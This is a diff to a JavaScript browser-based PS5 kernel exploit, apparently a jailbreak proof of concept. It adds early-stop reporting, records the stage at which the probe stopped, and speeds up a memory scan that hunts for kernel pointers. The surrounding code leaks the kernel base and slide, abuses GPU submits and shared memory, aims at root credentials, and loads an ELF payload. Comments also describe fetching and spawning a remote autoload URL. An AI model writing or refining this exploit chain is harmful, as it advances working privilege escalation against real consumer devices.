@@ -192,6 +192,29 @@ function p1410Str(s) {
 }
 function p1410Sync(tag, data) { try { send_beacon_sync(tag, data); } catch (e) {} }
 
+// Early exit for a stopped probe. Once q.stop is set, poc_run answers every
+// remaining round with a lone getpid and never reaches a cleanup phase, so the
+// loop would otherwise idle until P1410_ROUNDS - 1 (~15 s at 40 ms per round) and
+// only then report a generic "tail page missed". Report the stop now; fds are
+// left as they were (no cleanup runs on this path either way).
+function p1410StopSettle(fallbackStage) {
+  const q = p1410;
+  if (q.stopSettled) return true;
+  q.stopSettled = true;
+  const h64 = (x) => '0x' + BigInt.asUintN(64, x === undefined || x === null ? 0n : x).toString(16).padStart(16, '0');
+  const stuck = !!q.gcStuck;
+  // q.stopStage says which check stopped the probe; the fallback only says when
+  // the settle happened (older stops raised before this round).
+  const stage = q.stopStage || fallbackStage;
+  const tries = q.tails && q.tails.length ? (q.tailIdx || 0) + 1 : 0;
+  globalThis.PS5_PROBE_SUCCESS = false;
+  globalThis.PS5_PROBE_KIND = 'P1410';
+  globalThis.PS5_PROBE_GC_STUCK = stuck;
+  globalThis.PS5_PROBE_MESSAGE = stuck ? 'GC/GPU submit stuck (EAGAIN) — fully power off the PS5' : ('probe stopped early (' + stage + ')');
+  p1410Sync('P1410$', `leak=${q.leak}|slide=0x${(q.slide || 0n).toString(16)}|ready=0|hit=-1|rootOk=0|pid=${q.pid === undefined ? 0 : q.pid}|dmap=${h64(q.dmapBase)}|alias=${h64(q.dmapAlias)}|pageOk=0|aliasOk=0|verifyOk=0|rootFinal=0|cleanup=0|rangeEnd=${q.cleanupEnd === undefined ? -1 : q.cleanupEnd}|testOk=0|copyOk=0|gpuDirect=0|jitBits=0|jxOk=0|jxEax=0x0|elfOk=0|elfLoads=0|elfRela=0|elfSym=0|elfUnres=0|chunksOk=0|imageOk=0|stubOk=0|entryOut=-999|entryOk=0|kpM=-1|kpV=-1|kpP=-1,-1|kpipe=0x0|kdata=0x0|tries=${tries}/${q.tails ? q.tails.length : 0}|fb=${q.fbCount || 0}|phase=stopped|stage=${stage}|err=-1`);
+  return true;
+}
+
 // Optional Tester-mode handoff (same as probe757): the Tester server injects
 // HEN_AUTOLOAD_URL into index.html. After a successful probe, ask local
 // socksrv (TCP 9021) to fetch that URL over HTTP and spawn it; no inbound
@@ -287,6 +310,12 @@ function p1410Scan(addr, pages) {
   const res = {pat:0, zero:0, kptr:0, other:0, pages:'', cap4k:[], cap8k:[], cap16k:[], tails:[], near:[], ptrs:[]};
   let b;
   try { b = read_buffer(addr, pages * P1410_SZ); } catch (e) { res.err = String(e); return res; }
+  // Classify each qword from its two 32-bit halves instead of building a BigInt
+  // per 8-byte window. The rules below are the 8-byte ones (P1410_PAT, zero,
+  // >= 0x800000000, else other; tail = non-zero, low 14 bits clear,
+  // 0xffff800000000000 <= x < 0xffffffff00000000) and only tail candidates
+  // allocate a BigInt. Per-window BigInts here added GC pressure on the page.
+  const patHi = Number(P1410_PAT >> 32n), patLo = Number(P1410_PAT & 0xffffffffn);
   let ps = [];
   for (let pg = 0; pg < pages; pg++) {
     const base = pg * P1410_SZ;
@@ -299,12 +328,13 @@ function p1410Scan(addr, pages) {
     if (cap === 0x2000) res.cap8k.push(pg);
     if (cap === 0x4000) res.cap16k.push(pg);
     for (let oo = 0; oo < P1410_SZ; oo += 8) {
-      const x = p1410U64(b, base + oo);
-      if (x === P1410_PAT) pp++;
-      else if (x === 0n) pz++;
-      else if (x >= 0x800000000n) { pk++; res.kptr++; }
+      const lo = p1410U32(b, base + oo), hi = p1410U32(b, base + oo + 4);
+      if (hi === patHi && lo === patLo) pp++;
+      else if (hi === 0 && lo === 0) pz++;
+      else if (hi >= 8) { pk++; res.kptr++; }
       else { po++; res.other++; }
-      if (x !== 0n && (x & 0x3fffn) === 0n && x >= 0xffff800000000000n && x < 0xffffffff00000000n) {
+      if (hi >= 0xffff8000 && hi < 0xffffffff && (lo & 0x3fff) === 0) {
+        const x = (BigInt(hi) << 32n) | BigInt(lo);
         if (res.ptrs.length < 20) res.ptrs.push(`p${pg}+0x${oo.toString(16)}=0x${x.toString(16)}`);
         if (oo === 8) tail8 = x;
       }
@@ -477,7 +507,7 @@ function poc_prepare() {
   write64(q.submitBufW + 8, BigInt(q.ibRecW));
   q.gcFd = -1; q.shmFd = -1; q.shm2Fd = -1; q.xferFd = -1; q.drainFd = -1; q.drain2Fd = -1; q.sv0 = -1; q.sv1 = -1; q.zeroFd = -1; q.rtmFd = -1;
   q.firstDup = -1; q.lastDup = -1; q.preEndFd = -1;
-  q.stop = false; q.leak = 'n/a'; q.leakCand = []; q.tails = []; q.tailIdx = 0; q.fbCount = 0;
+  q.stop = false; q.stopSettled = false; q.stopStage = ''; q.leak = 'n/a'; q.leakCand = []; q.tails = []; q.tailIdx = 0; q.fbCount = 0;
   q.tailWriteR = 16; q.injStart = 17; q.injN = 0; q.probeR = 17; q.credR = 18; q.rootR = 19; q.phaseR = 20;
   q.cleanupInitQueued = false; q.cleanupInitDone = false; q.finalEmitted = false;
   q.exploitReady = false; q.p24pg = -1; q.p24FromC2 = false; q.tbBpg = -1; q.tbOff = -1; q.tbFp = '0'; q.tbCount = 0; q.candFds = []; q.hitFd = -1; q.fakeK = 0n; q.wantFake = -1; q.kBase = 0n; q.slide = 0n; q.slideCount = 0; q.readSafe = false; q.expRead = -1;
@@ -1443,6 +1473,9 @@ function poc_done() {
   const rv = (tag) => num(v[q.ridx[tag]]);
   const SC = (globalThis.CLOSE_APPCACHE !== false);
   const rawR = globalThis.POC_ROUND;
+  // A stop raised before this round settles here, unless a round-specific
+  // branch below reports it with its own diagnostic beacon (rounds 1, 8, 9, 15).
+  if (q.stop && rawR !== 1 && rawR !== 8 && rawR !== 9 && rawR !== 15) return p1410StopSettle('R' + rawR);
   if (SC && rawR === 0) {
     const T = { 0x8000: 'r', 0xc000: 's', 0x2000: 'c', 0x1000: 'p', 0x4000: 'd', 0x6000: 'b', 0xa000: 'l' };
     let prof = '', reg = [], appFds = [], haveShm = false;
@@ -1473,11 +1506,11 @@ function poc_done() {
     const err = p1410ReadErrno(v, q);
     try { q.pid = Number(BigInt.asIntN(64, v[0])); } catch (e) { q.pid = -1; }
     p1410Sync('P1410A', `pid=${q.pid}|gc=${q.gcFd}|shm=${q.shmFd}|xfer=${q.xferFd}|shm2=${q.shm2Fd}|drain=${q.drainFd}/${q.drain2Fd}|sv=${q.sv0},${q.sv1}|zero=${q.zeroFd}|rtmFd=${q.rtmFd}|err=${err}`);
-    if (q.gcFd < 0 || q.shmFd < 0 || q.xferFd < 0 || q.shm2Fd < 0 || (P1410_DRAIN_WRITES > 0 && (q.drainFd < 0 || q.drain2Fd < 0)) || q.zeroFd < 0 || q.sv0 < 0 || q.sv1 < 0 || q.rtmFd < 0) q.stop = true;
+    if (q.gcFd < 0 || q.shmFd < 0 || q.xferFd < 0 || q.shm2Fd < 0 || (P1410_DRAIN_WRITES > 0 && (q.drainFd < 0 || q.drain2Fd < 0)) || q.zeroFd < 0 || q.sv0 < 0 || q.sv1 < 0 || q.rtmFd < 0) { q.stop = true; q.stopStage = 'fd_open'; }
     return false;
   }
   if (R === 1) {
-    if (q.stop) { p1410Sync('P1410B', 'stopped'); return false; }
+    if (q.stop) { p1410Sync('P1410B', 'stopped'); return p1410StopSettle('R1'); }
     let rtmInfo = 'none';
     try {
       const rec = rv('rtm_recv');
@@ -1504,7 +1537,7 @@ function poc_done() {
       const verdict = q.doClose ? 'slim-transient' : (fdp === 14 ? 'slim' : fdp === 17 ? 'fat' : 'unknown');
       p1410Sync('CONSOLE_DETECT', `verdict=${verdict}|firstDup=${fdp}|closed=${q.doClose ? 1 : 0}|gc=${q.gcFd}`);
     }
-    if (mmP !== P1410_P || mmD !== P1410_DST || mmC !== P1410_CMD || mmS !== P1410_SRC || zD !== P1410_DST_LEN || zC !== P1410_SZ || zS !== P1410_SZ || ml !== 0 || wc !== P1410_PAGES * 0x1c || rc !== P1410_PAGES * 0x1c || sub !== 0 || sl !== 0 || !ctl || q.firstDup < 0) q.stop = true;
+    if (mmP !== P1410_P || mmD !== P1410_DST || mmC !== P1410_CMD || mmS !== P1410_SRC || zD !== P1410_DST_LEN || zC !== P1410_SZ || zS !== P1410_SZ || ml !== 0 || wc !== P1410_PAGES * 0x1c || rc !== P1410_PAGES * 0x1c || sub !== 0 || sl !== 0 || !ctl || q.firstDup < 0) { q.stop = true; q.stopStage = q.gcStuck ? 'r1_gate_gc' : 'r1_gate'; }
     if (!q.stop) p1410BuildReadPm4(q.pm4, P1410_P, P1410_DST + P1410_VPLEN);
     return false;
   }
@@ -1512,26 +1545,26 @@ function poc_done() {
     if (R === 2) {
       const mmP2 = rv('mmapP2'), ml2 = rv('mlockP2'), err = p1410ReadErrno(v, q);
       p1410Sync('P1410C', `mmapP2=0x${(mmP2 >>> 0).toString(16)}|mlockP2=${ml2}|err=${err}`);
-      if (mmP2 !== P1410_P2 || ml2 !== 0) q.stop = true;
+      if (mmP2 !== P1410_P2 || ml2 !== 0) { q.stop = true; q.stopStage = 'mmap_p2'; }
     }
     return false;
   }
   if (R === 8) {
-    if (q.stop) { p1410Sync('P1410D', 'stopped'); return false; }
+    if (q.stop) { p1410Sync('P1410D', 'stopped'); return p1410StopSettle('R8'); }
     q.preEndFd = rv('dupPreEnd');
     const err = p1410ReadErrno(v, q);
     p1410Sync('P1410D', `preEndFd=${q.preEndFd}|err=${err}`);
     return false;
   }
   if (R === 9) {
-    if (q.stop) { p1410Sync('P1410D2', 'stopped'); return false; }
+    if (q.stop) { p1410Sync('P1410D2', 'stopped'); return p1410StopSettle('R9'); }
     const err = p1410ReadErrno(v, q);
     p1410Sync('P1410D2', `mpc=${rv('mprotectCOW')}|mpg=${rv('mprotectGPUW')}|tr0=${rv('trunc0')}|mpc2=${rv('mprotectCOW2')}|mpg2=${rv('mprotectGPUW2')}|tr2=${rv('trunc2')}|split=${P1410_SPLIT_FREE ? 1 : 0}|drainW=${P1410_DRAIN_WRITES}|d9a=${q.d9aCount || 0}|expDups=${q.expectedDups || 0}|err=${err}`);
     return false;
   }
   if (R >= 10 && R <= 14) return false;
   if (R === 15) {
-    if (q.stop) { p1410Sync('P1410E', 'stopped'); return false; }
+    if (q.stop) { p1410Sync('P1410E', 'stopped'); return p1410StopSettle('R15'); }
     q.lastDup = rv('dupEnd');
     const c1 = p1410Scan(P1410_DST + P1410_VPLEN, P1410_PAGES);
     const c2 = p1410Scan(P1410_DST + 2 * P1410_VPLEN, P1410_PAGES);
